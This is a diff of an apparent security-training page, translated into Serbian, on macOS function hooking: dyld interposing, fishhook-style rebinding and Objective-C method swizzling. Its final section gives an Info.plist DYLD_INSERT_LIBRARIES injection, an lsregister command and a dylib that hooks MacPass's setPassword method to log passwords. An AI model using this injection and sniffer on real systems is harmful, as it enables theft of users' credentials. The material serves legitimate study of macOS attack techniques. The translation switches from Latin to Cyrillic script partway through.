@@ -1,50 +1,55 @@
-# macOS Function Hooking
+# <span class="translation-source-anchor" id="macos-function-hooking"></span>Presretanje funkcija u macOS-u
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Function Interposing
+## <span class="translation-source-anchor" id="function-interposing"></span>Umetanje između funkcija
 
-Kreirajte **dylib** sa odeljkom **`__interpose` (`__DATA___interpose`)** (ili odeljkom označenim zastavicom **`S_INTERPOSING`**) koji sadrži torke **pokazivača na funkcije** koje upućuju na **originalne** i **zamenske** funkcije.
+Napravite **dylib** sa odeljkom **`__interpose` (`__DATA___interpose`)** (ili odeljkom označenim sa **`S_INTERPOSING`**) koji sadrži torke **pokazivača na funkcije** koje upućuju na **originalne** i **zamenske** funkcije.
 
-Zatim **ubacite** dylib pomoću **`DYLD_INSERT_LIBRARIES`** (interposing mora da se izvrši pre učitavanja glavne aplikacije). Očigledno je da se [**ograničenja** koja se primenjuju na upotrebu **`DYLD_INSERT_LIBRARIES``** primenjuju i ovde](macos-library-injection/index.html#check-restrictions).
+Zatim **ubacite** dylib pomoću **`DYLD_INSERT_LIBRARIES`** (ubacivanje između funkcija mora da se obavi pre nego što se učita glavna aplikacija). Očigledno je da se i ovde [primenjuju **ograničenja** za upotrebu promenljive **`DYLD_INSERT_LIBRARIES`** ](macos-library-injection/index.html#check-restrictions).
 
-### Interpose printf
+### <span class="translation-source-anchor" id="interpose-printf"></span>Presretanje printf-a
 
 {{#tabs}}
 {{#tab name="interpose.c"}}
+
 ```c:interpose.c" overflow="wrap
 // gcc -dynamiclib interpose.c -o interpose.dylib
 #include <stdio.h>
 #include <stdarg.h>
 
 int my_printf(const char *format, ...) {
-//va_list args;
-//va_start(args, format);
-//int ret = vprintf(format, args);
-//va_end(args);
+    //va_list args;
+    //va_start(args, format);
+    //int ret = vprintf(format, args);
+    //va_end(args);
 
-int ret = printf("Hello from interpose\n");
-return ret;
+    int ret = printf("Hello from interpose\n");
+    return ret;
 }
 
 __attribute__((used)) static struct { const void *replacement; const void *replacee; } _interpose_printf
 __attribute__ ((section ("__DATA,__interpose"))) = { (const void *)(unsigned long)&my_printf, (const void *)(unsigned long)&printf };
 ```
+
 {{#endtab}}
 
 {{#tab name="hello.c"}}
+
 ```c
 //gcc hello.c -o hello
 #include <stdio.h>
 
 int main() {
-printf("Hello World!\n");
-return 0;
+    printf("Hello World!\n");
+    return 0;
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="interpose2.c"}}
+
 ```c
 // Just another way to define an interpose
 // gcc -dynamiclib interpose2.c -o interpose2.dylib
@@ -52,24 +57,26 @@ return 0;
 #include <stdio.h>
 
 #define DYLD_INTERPOSE(_replacement, _replacee) \
-__attribute__((used)) static struct { \
-const void* replacement; \
-const void* replacee; \
-} _interpose_##_replacee __attribute__ ((section("__DATA, __interpose"))) = { \
-(const void*) (unsigned long) &_replacement, \
-(const void*) (unsigned long) &_replacee \
-};
+    __attribute__((used)) static struct { \
+        const void* replacement; \
+        const void* replacee; \
+    } _interpose_##_replacee __attribute__ ((section("__DATA, __interpose"))) = { \
+        (const void*) (unsigned long) &_replacement, \
+        (const void*) (unsigned long) &_replacee \
+    };
 
 int my_printf(const char *format, ...)
 {
-int ret = printf("Hello from interpose\n");
-return ret;
+    int ret = printf("Hello from interpose\n");
+    return ret;
 }
 
 DYLD_INTERPOSE(my_printf,printf);
 ```
+
 {{#endtab}}
 {{#endtabs}}
+
 ```bash
 DYLD_INSERT_LIBRARIES=./interpose.dylib ./hello
 Hello from interpose
@@ -77,32 +84,36 @@ Hello from interpose
 DYLD_INSERT_LIBRARIES=./interpose2.dylib ./hello
 Hello from interpose
 ```
+
 > [!WARNING]
-> **`DYLD_PRINT_INTERPOSING`** env varijabla može da se koristi za otklanjanje grešaka pri interposing-u i ispisivaće proces interposing-a.
+> Promenljiva okruženja **`DYLD_PRINT_INTERPOSING`** može da se koristi za otklanjanje grešaka pri ubacivanju između funkcija i ispisuje njegov tok.
 
-Takođe imajte na umu da se **interposing odvija između procesa i učitanih biblioteka**; ne funkcioniše sa kešom deljenih biblioteka.
+Imajte na umu i da se **ubacivanje između funkcija odvija između procesa i učitanih biblioteka**; ne funkcioniše sa kešom deljenih biblioteka.
 
-### Dynamic Interposing
+### <span class="translation-source-anchor" id="dynamic-interposing"></span>Dinamičko ubacivanje između funkcija
 
-Sada je takođe moguće dinamički izvršiti interposing funkcije pomoću funkcije **`dyld_dynamic_interpose`**. Ovo omogućava da se funkcija **programski** interpose-uje tokom **runtime-a**, umesto da se to radi samo na **početku**.
+Sada je moguće i dinamički umetnuti funkciju pomoću funkcije **`dyld_dynamic_interpose`**. To omogućava da se funkcija **programski** umetne tokom **izvršavanja** , umesto da se to radi samo na **početku**.
 
-Potrebno je samo navesti **tuples** funkcije koju treba zameniti i **replacement** funkcije.
+Potrebno je samo navesti **torke** sa **funkcijom koju treba zameniti i zamenskom** funkcijom.
+
 ```c
 struct dyld_interpose_tuple {
-const void* replacement;
-const void* replacee;
+    const void* replacement;
+    const void* replacee;
 };
 extern void dyld_dynamic_interpose(const struct mach_header* mh,
-const struct dyld_interpose_tuple array[], size_t count);
+        const struct dyld_interpose_tuple array[], size_t count);
 ```
-### Import Table Rebinding (fishhook-style)
 
-Ako već imate izvršavanje koda **unutar procesa** i želite da zakačite **uveženu C funkciju** bez ponovnog pokretanja cilja, veoma čest primitiv je **ponovno povezivanje simbola** (popularizovao ga je **`fishhook`**).
+### <span class="translation-source-anchor" id="import-table-rebinding-fishhook-style"></span>Prevezivanje tabele uvoza (u stilu fishhook-a)
 
-Umesto korišćenja odeljka **`__interpose`**, ova tehnika prolazi kroz Mach-O metapodatke (`__LINKEDIT` -> tabela indirektnih simbola -> `__la_symbol_ptr` / `__nl_symbol_ptr`) i **prepisuje import slot** koji koristi trenutna slika. Ovo je veoma korisno za hookovanje funkcija u **već pokrenutom** procesu ili za hookovanje **samo jedne slike** pomoću `rebind_symbols_image`.<sup>[[2]](#references)</sup>
+Ako već možete da izvršavate kod **unutar procesa** i želite da presretnete **uvezenu C funkciju** bez ponovnog pokretanja ciljnog procesa, veoma česta primitivna tehnika je **prevezivanje simbola** (koju je popularizovao **`fishhook`**).
+
+Umesto odeljka **`__interpose`** , ova tehnika prolazi kroz metapodatke Mach-O-a (`__LINKEDIT` -> tabela indirektnih simbola -> `__la_symbol_ptr` / `__nl_symbol_ptr`) i **prepisuje uvozni slot** koji koristi trenutna slika. Ovo je veoma korisno za presretanje funkcija u procesu koji je **već pokrenut** ili za presretanje funkcija samo u **jednoj slici** pomoću **`rebind_symbols_image`**.<sup>[[2]](#references)</sup>
 
 > [!TIP]
-> Ovo utiče samo na pozive koji zaista prolaze kroz **import pointer**. Ako se ciljna funkcija poziva direktno unutar iste slike, ne postoji import slot koji bi mogao da se prepiše, pa ova tehnika neće detektovati to mesto poziva.
+> Ovo utiče samo na pozive koji zaista prolaze kroz **uvozni pokazivač**. Ako se ciljna funkcija **poziva direktno unutar iste slike**, nema uvoznog slota koji bi se mogao prepisati, pa ova tehnika neće obuhvatiti to mesto poziva.
+
 ```c
 // clang -dynamiclib fishhook_demo.c fishhook.c -o fishhook_demo.dylib
 #include <stdio.h>
@@ -112,43 +123,45 @@ Umesto korišćenja odeljka **`__interpose`**, ova tehnika prolazi kroz Mach-O m
 static int (*real_close)(int);
 
 int hooked_close(int fd) {
-fprintf(stderr, "[+] close(%d)\n", fd);
-return real_close(fd);
+    fprintf(stderr, "[+] close(%d)\n", fd);
+    return real_close(fd);
 }
 
 __attribute__((constructor))
 static void install(void) {
-struct rebinding rb = {"close", hooked_close, (void *)&real_close};
-rebind_symbols(&rb, 1);
+    struct rebinding rb = {"close", hooked_close, (void *)&real_close};
+    rebind_symbols(&rb, 1);
 }
 ```
 
 ```bash
 DYLD_INSERT_LIBRARIES=./fishhook_demo.dylib ./hello
 ```
-Na novijim verzijama macOS-a mnoge mete za rebinding više se ne nalaze na upisivim stranicama **`__DATA`**. Rebinders obično moraju privremeno da učine **`__DATA_CONST`** upisivim pre patchovanja pointera. Osim toga, na Apple Silicon / **`arm64e`** treba očekivati autentifikovane pointere i dodatnu indirekciju u **`__AUTH_CONST.__auth_got`**, pa rebinder koji skenira samo klasične sekcije lazy/non-lazy symbol pointera može propustiti neka mesta poziva.<sup>[[3]](#references)</sup>
+
+U novijim verzijama macOS-a, mnogi ciljevi prevezivanja više se ne nalaze na stranicama **`__DATA`** sa dozvolom upisa. Alatima za prevezivanje obično je potrebno da privremeno omoguće upis u **`__DATA_CONST`** pre nego što zakrpe pokazivač. Osim toga, na Apple Silicon-u / **`arm64e`** treba očekivati autentifikovane pokazivače i dodatnu indirekciju u **`__AUTH_CONST.__auth_got`**, pa alat za prevezivanje koji skenira samo klasične odeljke pokazivača simbola sa lenjim i bezlenjim povezivanjem može da propusti neka mesta poziva.<sup>[[3]](#references)</sup>
 
 > [!CAUTION]
-> ABI **`arm64e`** koristi **Pointer Authentication (PAC)** za mnoge function pointere. Slepo upisivanje pointera koje je ranije funkcionisalo na Intelu može pokvariti mesto poziva na Apple Silicon-u. Kada pišete sopstveni rebinder ili inline hooker, budite spremni da koristite pomoćne funkcije iz **`<ptrauth.h>`**, kao što su **`ptrauth_sign_unauthenticated`** ili **`ptrauth_auth_and_resign`**, i posebno testirajte na **`arm64e`** metama.
+> ABI za **`arm64e`** koristi **autentifikaciju pokazivača (PAC)** za mnoge pokazivače na funkcije. Nepažljivo upisivanje pokazivača, koje je ranije funkcionisalo na Intel-u, može da pokvari mesto poziva na Apple Silicon-u. Kada pišete sopstveni alat za prevezivanje ili umetanje inline koda, budite spremni da koristite pomoćne funkcije iz **`<ptrauth.h>`** , kao što su **`ptrauth_sign_unauthenticated`** ili **`ptrauth_auth_and_resign`** , a testirajte posebno na ciljevima **`arm64e`** .
 
 Za više detalja o **`__AUTH`**, **`__AUTH_CONST`** i **`__auth_got`**, pogledajte [ovu stranicu](../macos-apps-inspecting-debugging-and-fuzzing/objects-in-memory.md).
 
-## Method Swizzling
+## <span class="translation-source-anchor" id="method-swizzling"></span>Zamena implementacija metoda
 
-U ObjectiveC-u se metoda poziva na sledeći način: **`[myClassInstance nameOfTheMethodFirstParam:param1 secondParam:param2]`**
+U Objective-C-u se metod poziva ovako: **`[myClassInstance nameOfTheMethodFirstParam:param1 secondParam:param2]`**
 
-Potrebni su **objekat**, **metoda** i **parametri**. Kada se metoda pozove, šalje se **msg** pomoću funkcije **`objc_msgSend`**: `int i = ((int (*)(id, SEL, NSString *, NSString *))objc_msgSend)(someObject, @selector(method1p1:p2:), value1, value2);`
+Potrebni su **objekat**, **metod** i **parametri**. A kada se metod pozove, **šalje se poruka** pomoću funkcije **`objc_msgSend`**: `int i = ((int (*)(id, SEL, NSString *, NSString *))objc_msgSend)(someObject, @selector(method1p1:p2:), value1, value2);`
 
-Objekat je **`someObject`**, metoda je **`@selector(method1p1:p2:)`**, a argumenti su **value1**, **value2**.
+Objekat je **`someObject`**, metod je **`@selector(method1p1:p2:)`** , a argumenti su **value1** i **value2**.
 
-Prateći strukture objekta, moguće je doći do **niza metoda** u kojem su **nazivi** i **pointeri** ka kodu metoda **smešteni**.<sup>[[1]](#references)</sup>
+Prateći strukture objekta, moguće je doći do **niza metoda** u kojem se nalaze **nazivi** i **pokazivači** na kod metoda **nalaze**.<sup>[[1]](#references)</sup>
 
 > [!CAUTION]
-> Imajte na umu da se, pošto se metodama i klasama pristupa na osnovu njihovih naziva, ove informacije čuvaju u binarnom fajlu, pa ih je moguće preuzeti pomoću `otool -ov </path/bin>` ili [`class-dump </path/bin>`](https://github.com/nygard/class-dump)
+> Imajte na umu da se metodima i klasama pristupa na osnovu njihovih naziva, pa su ti podaci sačuvani u binarnoj datoteci i mogu se preuzeti pomoću `otool -ov </path/bin>` ili [`class-dump </path/bin>`](https://github.com/nygard/class-dump)
 
-### Pristup raw metodama
+### <span class="translation-source-anchor" id="accessing-the-raw-methods"></span>Pristup sirovim metodama
 
 Moguće je pristupiti informacijama o metodama, kao što su naziv, broj parametara ili adresa, kao u sledećem primeru:
+
 ```objectivec
 // gcc -framework Foundation test.m -o test
 
@@ -157,69 +170,71 @@ Moguće je pristupiti informacijama o metodama, kao što su naziv, broj parameta
 #import <objc/message.h>
 
 int main() {
-// Get class of the variable
-NSString* str = @"This is an example";
-Class strClass = [str class];
-NSLog(@"str's Class name: %s", class_getName(strClass));
+    // Get class of the variable
+    NSString* str = @"This is an example";
+    Class strClass = [str class];
+    NSLog(@"str's Class name: %s", class_getName(strClass));
 
-// Get parent class of a class
-Class strSuper = class_getSuperclass(strClass);
-NSLog(@"Superclass name: %@",NSStringFromClass(strSuper));
+    // Get parent class of a class
+    Class strSuper = class_getSuperclass(strClass);
+    NSLog(@"Superclass name: %@",NSStringFromClass(strSuper));
 
-// Get information about a method
-SEL sel = @selector(length);
-NSLog(@"Selector name: %@", NSStringFromSelector(sel));
-Method m = class_getInstanceMethod(strClass,sel);
-NSLog(@"Number of arguments: %d", method_getNumberOfArguments(m));
-NSLog(@"Implementation address: 0x%lx", (unsigned long)method_getImplementation(m));
+    // Get information about a method
+    SEL sel = @selector(length);
+    NSLog(@"Selector name: %@", NSStringFromSelector(sel));
+    Method m = class_getInstanceMethod(strClass,sel);
+    NSLog(@"Number of arguments: %d", method_getNumberOfArguments(m));
+    NSLog(@"Implementation address: 0x%lx", (unsigned long)method_getImplementation(m));
 
-// Iterate through the class hierarchy
-NSLog(@"Listing methods:");
-Class currentClass = strClass;
-while (currentClass != NULL) {
-unsigned int inheritedMethodCount = 0;
-Method* inheritedMethods = class_copyMethodList(currentClass, &inheritedMethodCount);
+    // Iterate through the class hierarchy
+    NSLog(@"Listing methods:");
+    Class currentClass = strClass;
+    while (currentClass != NULL) {
+        unsigned int inheritedMethodCount = 0;
+        Method* inheritedMethods = class_copyMethodList(currentClass, &inheritedMethodCount);
 
-NSLog(@"Number of inherited methods in %s: %u", class_getName(currentClass), inheritedMethodCount);
+        NSLog(@"Number of inherited methods in %s: %u", class_getName(currentClass), inheritedMethodCount);
 
-for (unsigned int i = 0; i < inheritedMethodCount; i++) {
-Method method = inheritedMethods[i];
-SEL selector = method_getName(method);
-const char* methodName = sel_getName(selector);
-unsigned long address = (unsigned long)method_getImplementation(m);
-NSLog(@"Inherited method name: %s (0x%lx)", methodName, address);
-}
+        for (unsigned int i = 0; i < inheritedMethodCount; i++) {
+            Method method = inheritedMethods[i];
+            SEL selector = method_getName(method);
+            const char* methodName = sel_getName(selector);
+            unsigned long address = (unsigned long)method_getImplementation(m);
+            NSLog(@"Inherited method name: %s (0x%lx)", methodName, address);
+        }
 
-// Free the memory allocated by class_copyMethodList
-free(inheritedMethods);
-currentClass = class_getSuperclass(currentClass);
-}
+        // Free the memory allocated by class_copyMethodList
+        free(inheritedMethods);
+        currentClass = class_getSuperclass(currentClass);
+    }
 
-// Other ways to call uppercaseString method
-if([str respondsToSelector:@selector(uppercaseString)]) {
-NSString *uppercaseString = [str performSelector:@selector(uppercaseString)];
-NSLog(@"Uppercase string: %@", uppercaseString);
-}
+    // Other ways to call uppercaseString method
+    if([str respondsToSelector:@selector(uppercaseString)]) {
+        NSString *uppercaseString = [str performSelector:@selector(uppercaseString)];
+        NSLog(@"Uppercase string: %@", uppercaseString);
+    }
 
-// Using objc_msgSend directly
-NSString *uppercaseString2 = ((NSString *(*)(id, SEL))objc_msgSend)(str, @selector(uppercaseString));
-NSLog(@"Uppercase string: %@", uppercaseString2);
+    // Using objc_msgSend directly
+    NSString *uppercaseString2 = ((NSString *(*)(id, SEL))objc_msgSend)(str, @selector(uppercaseString));
+    NSLog(@"Uppercase string: %@", uppercaseString2);
 
-// Calling the address directly
-IMP imp = method_getImplementation(class_getInstanceMethod(strClass, @selector(uppercaseString))); // Get the function address
-NSString *(*callImp)(id,SEL) = (typeof(callImp))imp; // Generates a function capable to method from imp
-NSString *uppercaseString3 = callImp(str,@selector(uppercaseString)); // Call the method
-NSLog(@"Uppercase string: %@", uppercaseString3);
+    // Calling the address directly
+    IMP imp = method_getImplementation(class_getInstanceMethod(strClass, @selector(uppercaseString))); // Get the function address
+    NSString *(*callImp)(id,SEL) = (typeof(callImp))imp; // Generates a function capable to method from imp
+    NSString *uppercaseString3 = callImp(str,@selector(uppercaseString)); // Call the method
+    NSLog(@"Uppercase string: %@", uppercaseString3);
 
-return 0;
+    return 0;
 }
 ```
-### Method Swizzling with method_exchangeImplementations
 
-Funkcija **`method_exchangeImplementations`** omogućava **promenu** **adrese** **implementacije** **jedne funkcije u odnosu na drugu**.
+### <span class="translation-source-anchor" id="method-swizzling-with-method_exchangeimplementations"></span>Zamena implementacija metoda pomoću method_exchangeImplementations
+
+Funkcija **`method_exchangeImplementations`** omogućava da se **promeni** **adresa** **implementacije** **jedne funkcije u adresu implementacije druge**.
 
 > [!CAUTION]
-> Dakle, kada se pozove funkcija, **izvršava se druga funkcija**.
+> Dakle, kada se pozove jedna funkcija, **izvršava se druga**.
+
 ```objectivec
 //gcc -framework Foundation swizzle_str.m -o swizzle_str
 
@@ -237,42 +252,44 @@ Funkcija **`method_exchangeImplementations`** omogućava **promenu** **adrese** 
 @implementation NSString (SwizzleString)
 
 - (NSString *)swizzledSubstringFromIndex:(NSUInteger)from {
-NSLog(@"Custom implementation of substringFromIndex:");
+    NSLog(@"Custom implementation of substringFromIndex:");
 
-// Call the original method
-return [self swizzledSubstringFromIndex:from];
+    // Call the original method
+    return [self swizzledSubstringFromIndex:from];
 }
 
 @end
 
 int main(int argc, const char * argv[]) {
-// Perform method swizzling
-Method originalMethod = class_getInstanceMethod([NSString class], @selector(substringFromIndex:));
-Method swizzledMethod = class_getInstanceMethod([NSString class], @selector(swizzledSubstringFromIndex:));
-method_exchangeImplementations(originalMethod, swizzledMethod);
+    // Perform method swizzling
+    Method originalMethod = class_getInstanceMethod([NSString class], @selector(substringFromIndex:));
+    Method swizzledMethod = class_getInstanceMethod([NSString class], @selector(swizzledSubstringFromIndex:));
+    method_exchangeImplementations(originalMethod, swizzledMethod);
 
-// We changed the address of one method for the other
-// Now when the method substringFromIndex is called, what is really called is swizzledSubstringFromIndex
-// And when swizzledSubstringFromIndex is called, substringFromIndex is really called
+    // We changed the address of one method for the other
+    // Now when the method substringFromIndex is called, what is really called is swizzledSubstringFromIndex
+    // And when swizzledSubstringFromIndex is called, substringFromIndex is really called
 
-// Example usage
-NSString *myString = @"Hello, World!";
-NSString *subString = [myString substringFromIndex:7];
-NSLog(@"Substring: %@", subString);
+    // Example usage
+    NSString *myString = @"Hello, World!";
+    NSString *subString = [myString substringFromIndex:7];
+    NSLog(@"Substring: %@", subString);
 
-return 0;
+    return 0;
 }
 ```
+
 > [!WARNING]
-> U ovom slučaju, ako **implementation code legit** metode **proverava** **method** **name**, mogao bi da **detektuje** ovaj swizzling i spreči njegovo izvršavanje.
+> U ovom slučaju, ako **kod implementacije legitimnog** metoda **proverava** **naziv** **metoda** , mogao bi **da otkrije** ovu zamenu implementacija i spreči njeno izvršavanje.
 >
 > Sledeća tehnika nema ovo ograničenje.
 
-### Method Swizzling with method_setImplementation
+### <span class="translation-source-anchor" id="method-swizzling-with-method_setimplementation"></span>Zamena implementacija metoda pomoću method_setImplementation
 
-Prethodni format je neobičan zato što menjate implementation 2 metode, jednu drugom. Korišćenjem funkcije **`method_setImplementation`** možete **promeniti** **implementation** jedne **method** u implementation druge.
+Prethodni način je neobičan, jer menjate implementacije dva metoda tako da zamene mesta. Pomoću funkcije **`method_setImplementation`** možete da **promenite** **implementaciju** jednog **metoda tako da koristi implementaciju drugog**.
 
-Samo zapamtite da **sačuvate adresu implementation-a originalne metode** ako ćete je pozivati iz nove implementation pre nego što je prepišete, jer će kasnije biti mnogo komplikovanije pronaći tu adresu.
+Samo zapamtite da **sačuvate adresu implementacije originalnog metoda** ako ćete je pozivati iz nove implementacije, pre nego što je prepišete, jer će kasnije biti mnogo teže pronaći tu adresu.
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <objc/runtime.h>
@@ -289,69 +306,75 @@ static IMP original_substringFromIndex = NULL;
 @implementation NSString (Swizzlestring)
 
 - (NSString *)swizzledSubstringFromIndex:(NSUInteger)from {
-NSLog(@"Custom implementation of substringFromIndex:");
+    NSLog(@"Custom implementation of substringFromIndex:");
 
-// Call the original implementation using objc_msgSendSuper
-return ((NSString *(*)(id, SEL, NSUInteger))original_substringFromIndex)(self, _cmd, from);
+    // Call the original implementation using objc_msgSendSuper
+    return ((NSString *(*)(id, SEL, NSUInteger))original_substringFromIndex)(self, _cmd, from);
 }
 
 @end
 
 int main(int argc, const char * argv[]) {
-@autoreleasepool {
-// Get the class of the target method
-Class stringClass = [NSString class];
+    @autoreleasepool {
+        // Get the class of the target method
+        Class stringClass = [NSString class];
 
-// Get the swizzled and original methods
-Method originalMethod = class_getInstanceMethod(stringClass, @selector(substringFromIndex:));
+        // Get the swizzled and original methods
+        Method originalMethod = class_getInstanceMethod(stringClass, @selector(substringFromIndex:));
 
-// Get the function pointer to the swizzled method's implementation
-IMP swizzledIMP = method_getImplementation(class_getInstanceMethod(stringClass, @selector(swizzledSubstringFromIndex:)));
+        // Get the function pointer to the swizzled method's implementation
+        IMP swizzledIMP = method_getImplementation(class_getInstanceMethod(stringClass, @selector(swizzledSubstringFromIndex:)));
 
-// Swap the implementations
-// It return the now overwritten implementation of the original method to store it
-original_substringFromIndex = method_setImplementation(originalMethod, swizzledIMP);
+        // Swap the implementations
+        // It return the now overwritten implementation of the original method to store it
+        original_substringFromIndex = method_setImplementation(originalMethod, swizzledIMP);
 
-// Example usage
-NSString *myString = @"Hello, World!";
-NSString *subString = [myString substringFromIndex:7];
-NSLog(@"Substring: %@", subString);
+        // Example usage
+        NSString *myString = @"Hello, World!";
+        NSString *subString = [myString substringFromIndex:7];
+        NSLog(@"Substring: %@", subString);
 
-// Set the original implementation back
-method_setImplementation(originalMethod, original_substringFromIndex);
+        // Set the original implementation back
+        method_setImplementation(originalMethod, original_substringFromIndex);
 
-return 0;
-}
+        return 0;
+    }
 }
 ```
-## Metodologija Hooking napada
 
-Na ovoj stranici razmatrani su različiti načini za hooking funkcija. Međutim, oni su podrazumevali **pokretanje koda unutar procesa koji se napada**.
+## <span class="translation-source-anchor" id="hooking-attack-methodology"></span>Metodologija napada presretanjem
 
-Da biste to uradili, najlakša tehnika je ubrizgavanje [Dyld-a putem environment variables ili hijacking-a](macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md). Međutim, pretpostavljam da bi se ovo moglo uraditi i putem [Dylib process injection-a](macos-ipc-inter-process-communication/index.html#dylib-process-injection-via-task-port).
+Na ovoj stranici razmotreni su različiti načini za presretanje funkcija. Međutim, oni su podrazumevali **pokretanje koda unutar procesa koji se napada**.
 
-Međutim, obe opcije su **ograničene** na **nezaštićene** binarne datoteke/procese. Pogledajte svaku tehniku da biste saznali više o ograničenjima.
+Да би се то урадило, најједноставнија техника је убацивање [Dyld-а помоћу променљивих окружења или отмице](macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md). Међутим, претпостављам да би то могло да се уради и путем [убацивања динамичке библиотеке у процес](macos-ipc-inter-process-communication/index.html#dylib-process-injection-via-task-port).
 
-Međutim, napad pomoću hooking-a funkcije je veoma specifičan: napadač će to uraditi kako bi **ukrao osetljive informacije iz procesa** (u suprotnom biste jednostavno izvršili process injection napad). Ove osetljive informacije mogu se nalaziti u aplikacijama koje je korisnik preuzeo, kao što je MacPass.
+Међутим, обе опције су **ограничене** на **незаштићене** бинарне датотеке/процесе. Погледајте опис сваке технике да бисте сазнали више о ограничењима.
 
-Vektor napada bi zato bio da se pronađe ranjivost ili ukloni potpis aplikacije, a zatim da se kroz Info.plist aplikacije ubrizga environment variable **`DYLD_INSERT_LIBRARIES`**, dodavanjem nečega poput:
+Међутим, напад пресретањем функција је веома специфичан; нападач ће то урадити да би **украо осетљиве информације из процеса** (иначе би једноставно извео напад убацивањем кода у процес). А те осетљиве информације могу се налазити у апликацијама које је корисник преузео, као што је MacPass.
+
+Дакле, нападач би покушао или да пронађе рањивост или да уклони потпис апликације, убаци променљиву окружења **`DYLD_INSERT_LIBRARIES`** у Info.plist апликације и дода нешто попут:
+
 ```xml
 <key>LSEnvironment</key>
 <dict>
-<key>DYLD_INSERT_LIBRARIES</key>
-<string>/Applications/Application.app/Contents/malicious.dylib</string>
+    <key>DYLD_INSERT_LIBRARIES</key>
+    <string>/Applications/Application.app/Contents/malicious.dylib</string>
 </dict>
 ```
-a zatim **ponovo registrujte** aplikaciju:
+
+а затим **поново регистровао** апликацију:
+
 ```bash
 /System/Library/Frameworks/CoreServices.framework/Frameworks/LaunchServices.framework/Support/lsregister -f /Applications/Application.app
 ```
-Dodajte u tu biblioteku hooking code za exfiltrate informacija: lozinki, poruka...
+
+У ту библиотеку додајте код за пресретање којим се извлаче информације: лозинке, поруке...
 
 > [!CAUTION]
-> Imajte na umu da u novijim verzijama macOS-a, ako **uklonite potpis** binarne datoteke aplikacije, a ona je prethodno bila pokrenuta, macOS **više neće izvršavati aplikaciju**.
+> Имајте на уму да у новијим верзијама macOS-а, ако **уклоните потпис** бинарне датотеке апликације, а она је претходно покренута, macOS **више неће покретати апликацију** .
 
-#### Primer biblioteke
+#### <span class="translation-source-anchor" id="library-example"></span>Пример библиотеке
+
 ```objectivec
 // gcc -dynamiclib -framework Foundation sniff.m -o sniff.dylib
 
@@ -368,29 +391,32 @@ static IMP real_setPassword = NULL;
 
 static BOOL custom_setPassword(id self, SEL _cmd, NSString* password, NSURL* keyFileURL)
 {
-// Function that will log the password and call the original setPassword(pass, file_path) method
-NSLog(@"[+] Password is: %@", password);
+    // Function that will log the password and call the original setPassword(pass, file_path) method
+    NSLog(@"[+] Password is: %@", password);
 
-// After logging the password call the original method so nothing breaks.
-return ((BOOL (*)(id,SEL,NSString*, NSURL*))real_setPassword)(self, _cmd,  password, keyFileURL);
+    // After logging the password call the original method so nothing breaks.
+    return ((BOOL (*)(id,SEL,NSString*, NSURL*))real_setPassword)(self, _cmd,  password, keyFileURL);
 }
 
 // Library constructor to execute
 __attribute__((constructor))
 static void customConstructor(int argc, const char **argv) {
-// Get the real method address to not lose it
-Class classMPDocument = NSClassFromString(@"MPDocument");
-Method real_Method = class_getInstanceMethod(classMPDocument, @selector(setPassword:keyFileURL:));
+    // Get the real method address to not lose it
+    Class classMPDocument = NSClassFromString(@"MPDocument");
+    Method real_Method = class_getInstanceMethod(classMPDocument, @selector(setPassword:keyFileURL:));
 
-// Make the original method setPassword call the fake implementation one
-IMP fake_IMP = (IMP)custom_setPassword;
-real_setPassword = method_setImplementation(real_Method, fake_IMP);
+    // Make the original method setPassword call the fake implementation one
+    IMP fake_IMP = (IMP)custom_setPassword;
+    real_setPassword = method_setImplementation(real_Method, fake_IMP);
 }
 ```
-## Reference
 
-- [1] [Method Swizzling - NSHipster](https://nshipster.com/method-swizzling/)
-- [2] [facebook/fishhook: Biblioteka koja pojednostavljuje proces dinamičkog ponovnog povezivanja simbola u Mach-O binarnim datotekama](https://github.com/facebook/fishhook)
-- [3] [Autentifikacija pokazivača — Clang dokumentacija](https://clang.llvm.org/docs/PointerAuthentication.html)
+## <span class="translation-source-anchor" id="references"></span>Literatura
+
+- [1] [Метода свизлинга — NSHipster](https://nshipster.com/method-swizzling/)
+- [2] [facebook/fishhook: Библиотека која поједностављује динамичко поновно повезивање симбола у Mach-O бинарним датотекама](https://github.com/facebook/fishhook)
+- [3] [Аутентификација показивача — документација за Clang](https://clang.llvm.org/docs/PointerAuthentication.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
+
+
